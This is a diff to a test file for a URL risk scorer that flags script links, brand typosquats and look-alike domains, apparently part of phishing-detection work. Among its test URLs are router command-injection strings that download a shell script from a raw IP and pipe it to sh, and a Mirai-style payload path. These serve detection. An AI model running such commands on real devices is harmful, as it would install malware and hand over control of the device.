@@ -29,10 +29,35 @@ describe("getUrlStructureRisk", () => {
     }
   });
 
-  it("still flags script-like extensions in the path", () => {
-    const risk = getUrlStructureRisk("https://example.com/install.ps1");
-    expect(risk.reasons.join(" ")).toMatch(/script or shell/i);
-    expect(risk.scoreDelta).toBeGreaterThan(0);
+  it.each([
+    ["https://example.com/install.ps1", ".ps1"],
+    ["http://45.33.20.10/bins/mirai.sh4", ".sh4"],
+    ["https://example.com/cgi-bin/login.pl/session", ".pl"],
+    ["https://example.com//a.sh?x=1", ".sh"],
+    ["https://example.com/get?file=setup.py", ".py"],
+    ["https://example.com/go?to=https%3A%2F%2Fcdn.example%2Frun.sh", ".sh"],
+    // A command injected into a router's web page, encoded or not.
+    ["http://45.33.20.10/shell?cd+/tmp;wget+http://9.9.9.9/jaws.sh;sh", ".sh"],
+    ["http://45.33.20.10/x?c=wget%20http%3A%2F%2F9.9.9.9%2Fa.sh%7Csh", ".sh"],
+  ])("flags the script file named in %s", (url, extension) => {
+    const risk = getUrlStructureRisk(url);
+    expect(risk.reasons).toContain(
+      `The URL references script or shell content such as ${extension}.`,
+    );
+    expect(risk.scoreDelta).toBeGreaterThanOrEqual(0.18);
+  });
+
+  it.each([
+    // Microsoft's sign-in link returning to SharePoint, and one level deeper.
+    "https://login.microsoftonline.com/common/oauth2/authorize?redirect_uri=https%3A%2F%2Fcontoso.sharepoint.com%2F_forms%2Fdefault.aspx",
+    "https://login.example.com/?state=u%3Dhttps%253A%252F%252Fallegro.pl%252Fkoszyk",
+    "https://accounts.example.com/login?return=https://bun.sh/docs&hint=jan@onet.pl",
+    "https://example.com/login?next=//allegro.pl/oferta",
+    "https://example.com/login?next=https%3A%2F%2Fcandles.shop%2F",
+    "https://example.com/index.shtml",
+    "https://example.com/i18n/messages.pl.js",
+  ])("does not read a site or a longer name as a script in %s", (url) => {
+    expect(getUrlStructureRisk(url)).toEqual({ scoreDelta: 0, reasons: [] });
   });
 
   it("flags domains one typo away from an impersonated brand", () => {
@@ -40,10 +65,30 @@ describe("getUrlStructureRisk", () => {
       "https://paypa1.com/login",
       "https://payapl.com/",
       "https://microsofl.com/",
+      // Four letters, and still typos.
+      "https://gmal.com/",
+      "https://yaho.com/",
+      "https://aple.com/",
     ]) {
       const risk = getUrlStructureRisk(url);
       expect(risk.reasons.join(" ")).toMatch(/one typo away/i);
       expect(risk.scoreDelta).toBeGreaterThanOrEqual(0.22);
+    }
+  });
+
+  it("does not call an ordinary word a typo of a brand", () => {
+    for (const url of [
+      "https://mail.ru/",
+      "https://mail.com/",
+      "https://apply.com/",
+      "https://cooking.com/",
+      "https://stream.example/",
+      "https://case.edu/",
+    ]) {
+      expect(getUrlStructureRisk(url), url).toEqual({
+        scoreDelta: 0,
+        reasons: [],
+      });
     }
   });
 
@@ -52,7 +97,27 @@ describe("getUrlStructureRisk", () => {
     expect(affix.reasons.join(" ")).toMatch(/extra words to "paypal"/i);
 
     const subdomain = getUrlStructureRisk("https://paypal.com.evil.example/");
-    expect(subdomain.reasons.join(" ")).toMatch(/subdomain of an unrelated/i);
+    expect(subdomain.reasons).toEqual([
+      'The hostname puts "paypal" in front of a different domain (evil.example).',
+    ]);
+    // On a shared host, what the tenant put in front of its own name.
+    const tenant = getUrlStructureRisk("https://paypal.com.foo.github.io/");
+    expect(tenant.reasons).toEqual([
+      'The hostname puts "paypal" in front of a different domain (foo.github.io).',
+    ]);
+  });
+
+  it("does not hold a shared host's own name against its tenants", () => {
+    for (const url of [
+      "https://foo.github.io/",
+      "https://foo.github.io/update/download",
+      "https://www.foo.github.io/",
+    ]) {
+      expect(getUrlStructureRisk(url), url).toEqual({
+        scoreDelta: 0,
+        reasons: [],
+      });
+    }
   });
 
   it("never flags known official brand domains", () => {
@@ -63,6 +128,16 @@ describe("getUrlStructureRisk", () => {
       "https://github.com/user/repo",
       "https://metamask.io/",
       "https://telegram.org/",
+      "https://www.amazon.de/ap/signin",
+      "https://www.amazon.com.au/",
+      "https://www.google.de/",
+      "https://www.google.co.jp/",
+      "https://www.yahoo.co.jp/",
+      "https://discord.gg/abc",
+      "https://paypal.me/foo",
+      "https://outlook.live.com/mail/",
+      "https://outlook.office.com/mail/",
+      "https://outlook.cloud.microsoft/mail/",
     ]) {
       const risk = getUrlStructureRisk(url);
       expect(risk.scoreDelta).toBe(0);
@@ -70,17 +145,34 @@ describe("getUrlStructureRisk", () => {
     }
   });
 
-  it("flags exact brand labels on unrelated registrable domains", () => {
-    for (const url of [
-      "https://google.support/account",
-      "https://paypal.github.io/login",
-      "https://paypal.pages.dev/login",
-      "https://paypal.claudeusercontent.com/login",
-      "https://paypal.tenant.cursorusercontent.com/login",
-      "https://paypal.tenant.aivencloud.com/login",
-    ]) {
+  it("flags exact brand names on domains that aren't known to be the brand's", () => {
+    for (const [url, domain, brand] of [
+      ["https://google.support/account", "google.support", "google"],
+      // A country ending alone proves nothing.
+      ["https://paypal.de/", "paypal.de", "paypal"],
+      ["https://amazon.xyz/", "amazon.xyz", "amazon"],
+      ["https://paypal.github.io/login", "paypal.github.io", "paypal"],
+      ["https://paypal.pages.dev/login", "paypal.pages.dev", "paypal"],
+      [
+        "https://paypal.claudeusercontent.com/login",
+        "paypal.claudeusercontent.com",
+        "paypal",
+      ],
+      [
+        "https://paypal.tenant.cursorusercontent.com/login",
+        "paypal.tenant.cursorusercontent.com",
+        "paypal",
+      ],
+      [
+        "https://paypal.tenant.aivencloud.com/login",
+        "paypal.tenant.aivencloud.com",
+        "paypal",
+      ],
+    ] as const) {
       const risk = getUrlStructureRisk(url);
-      expect(risk.reasons.join(" ")).toMatch(/unrelated domain/i);
+      expect(risk.reasons).toEqual([
+        `The domain (${domain}) uses the exact name "${brand}", but it isn't one of that brand's domains that we know.`,
+      ]);
       expect(risk.scoreDelta).toBeGreaterThanOrEqual(0.22);
     }
   });
